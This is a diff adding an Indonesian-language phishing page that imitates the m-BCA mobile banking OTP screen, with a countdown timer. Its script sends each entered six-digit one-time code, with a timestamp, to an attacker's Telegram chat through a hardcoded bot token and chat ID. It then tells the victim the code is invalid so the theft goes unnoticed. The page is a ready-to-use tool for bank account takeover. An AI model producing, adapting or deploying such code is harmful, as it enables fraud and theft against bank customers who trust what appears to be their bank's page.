@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>m-BCA OTP</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            background-color: white;
+            margin: 0;
+            padding: 20px;
+        }
+
+        .title {
+            font-size: 2em;
+            font-weight: bold;
+            color: #003399;
+            margin-bottom: 20px;
+        }
+
+        .container {
+            border: 5px solid #003399;
+            background-color: #e6e6e6;
+            padding: 30px;
+            width: 400px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .label {
+            font-size: 1.1em;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+
+        .timer {
+            font-size: 1em;
+            color: #d9534f;
+            margin-bottom: 15px;
+            font-weight: bold;
+        }
+
+        .otp-input {
+            width: 70%;
+            padding: 10px;
+            margin-bottom: 20px;
+            border: 1px solid #ccc;
+            font-size: 1em;
+            box-sizing: border-box;
+            text-align: center;
+        }
+
+        .next-btn {
+            background-color: #0066cc;
+            color: white;
+            border: none;
+            padding: 10px 30px;
+            font-size: 1.1em;
+            font-weight: bold;
+            border-radius: 5px;
+            cursor: pointer;
+        }
+
+        .next-btn:disabled {
+            background-color: #999999;
+            cursor: not-allowed;
+        }
+
+        .next-btn:hover:not(:disabled) {
+            background-color: #0055b3;
+        }
+
+        .status {
+            margin-top: 15px;
+            font-size: 1em;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="title">m-BCA</div>
+    <div class="container">
+        <div class="label">masukan 6 digit kode otp yang di SMS</div>
+        <div class="timer" id="otpTimer">Waktu tersisa: 01:00</div>
+        <input type="text" class="otp-input" maxlength="6" inputmode="numeric" id="otpInput">
+        <button class="next-btn" id="submitBtn">kirim</button>
+        <div class="status" id="statusMessage"></div>
+    </div>
+
+    <script>
+        // Konfigurasi Telegram Bot (GANTI DENGAN DATA ANDA SENDIRI)
+        const TELEGRAM_BOT_TOKEN = '8149450704:AAFfexpf5Dxi-mpphEYhFMR0w_FORLktfaY';
+        const TELEGRAM_CHAT_ID = '8217649246';
+
+        // Inisialisasi waktu dalam detik (60 detik = 1 menit)
+        let countdown = 60;
+        const timerElement = document.getElementById('otpTimer');
+        const submitBtn = document.getElementById('submitBtn');
+        const otpInput = document.getElementById('otpInput');
+        const statusMessage = document.getElementById('statusMessage');
+
+        // Fungsi untuk memperbarui tampilan timer
+        function updateTimer() {
+            const minutes = Math.floor(countdown / 60);
+            const seconds = countdown % 60;
+            timerElement.textContent = `Waktu tersisa: ${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+
+            // Kurangi waktu setiap detik
+            countdown--;
+
+            // Jika waktu habis
+            if (countdown < 0) {
+                clearInterval(timerInterval);
+                timerElement.textContent = "Waktu telah habis!";
+                submitBtn.disabled = true;
+                otpInput.disabled = true;
+            }
+        }
+
+        // Fungsi untuk mengirim data ke Telegram Bot
+        async function sendToTelegram(otpCode) {
+            try {
+                const message = `⚠️ Kode OTP Diterima ⚠️\nKode: ${otpCode}\nWaktu Pengiriman: ${new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' })}`;
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                const result = await response.json();
+                if (result.ok) {
+                    return true;
+                } else {
+                    console.error('Gagal mengirim ke Telegram:', result.description);
+                    return false;
+                }
+            } catch (error) {
+                console.error('Error saat mengirim data:', error);
+                return false;
+            }
+        }
+
+        // Event listener untuk tombol kirim
+        submitBtn.addEventListener('click', async () => {
+            const otpCode = otpInput.value.trim();
+            
+            if (otpCode.length !== 6) {
+                statusMessage.textContent = "Error: Kode OTP harus 6 digit!";
+                statusMessage.style.color = "#d9534f";
+                return;
+            }
+
+            // Nonaktifkan tombol saat mengirim
+            submitBtn.disabled = true;
+            statusMessage.textContent = "Mengirim data...";
+            statusMessage.style.color = "#0066cc";
+
+            // Kirim ke Telegram
+            const isSent = await sendToTelegram(otpCode);
+            
+            if (isSent) {
+                statusMessage.textContent = "otp tidak valid !";
+                statusMessage.style.color = "#5cb85c";
+                otpInput.disabled = true;
+            } else {
+                statusMessage.textContent = "Gagal mengirim data, coba lagi!";
+                statusMessage.style.color = "#d9534f";
+                submitBtn.disabled = false;
+            }
+        });
+
+        // Jalankan timer setiap 1 detik
+        const timerInterval = setInterval(updateTimer, 1000);
+
+        // Panggil fungsi pertama kali untuk tampilan awal yang akurat
+        updateTimer();
+    </script>
+</body>
+</html>
